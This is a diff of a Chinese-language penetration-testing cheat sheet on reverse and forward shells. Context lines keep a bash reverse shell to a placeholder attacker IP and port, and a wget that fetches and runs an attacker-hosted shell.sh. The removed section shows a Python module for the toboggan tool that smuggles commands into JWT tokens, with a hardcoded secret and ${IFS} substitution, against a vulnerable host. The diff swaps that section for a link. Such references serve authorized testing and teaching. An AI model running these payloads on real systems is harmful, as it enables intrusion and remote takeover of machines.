@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>正向 Shell
-
-当存在 RCE，但防火墙、NAT 或出站流量过滤阻止了反向 shell 时，可以通过 RCE 通道建立正向 shell，以获得半交互式会话。<sup>[[12]](#references)</sup>
-
-为此，推荐使用 [toboggan](https://github.com/n3rada/toboggan.git) 工具，它可以将命令执行原语封装成交互式会话。<sup>[[12]](#references)</sup>
-
-要使用 toboggan，请针对目标系统的 RCE 环境创建一个 Python 模块；其模块接口需要一个 `execute(command, timeout)` 函数，该函数会返回命令输出。<sup>[[12]](#references)</sup>例如，名为 `nix.py` 的模块可以按如下方式编写：
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-使用 toboggan 当前的命令行形式运行模块：<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-这会启动交互式会话。对于内置的 Burp Suite 后端，请使用 `toboggan --request burp_request.xml`；对于命令包装器后端，请使用 `toboggan --exec-wrapper '<command_template>'`。<sup>[[12]](#references)</sup>
-
-另一种选择是 `IppSec` 的正向 shell 实现 [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell)。<sup>[[13]](#references)</sup>
-
-你需要修改以下部分：<sup>[[13]](#references)</sup>
-
-- 易受攻击主机的 URL
-- 载荷的前缀和后缀（如果有）
-- 载荷的发送方式（标头？数据？其他信息？）
-
-然后，你可以**发送命令**，或使用 **`upgrade` 命令**来获取完整的 PTY；该实现会以约 1.3 秒的间隔轮询输出。<sup>[[13]](#references)</sup>
+如果现有的 RCE 通道可用，但防火墙、NAT 或出站过滤阻止了回连 shell，则改用通过 [RCE 通道转发的 shell](../forward-shells-over-rce.md)。
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash 参考手册：重定向](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Bash 参考手册：调用 Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Global Socket 部署说明](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
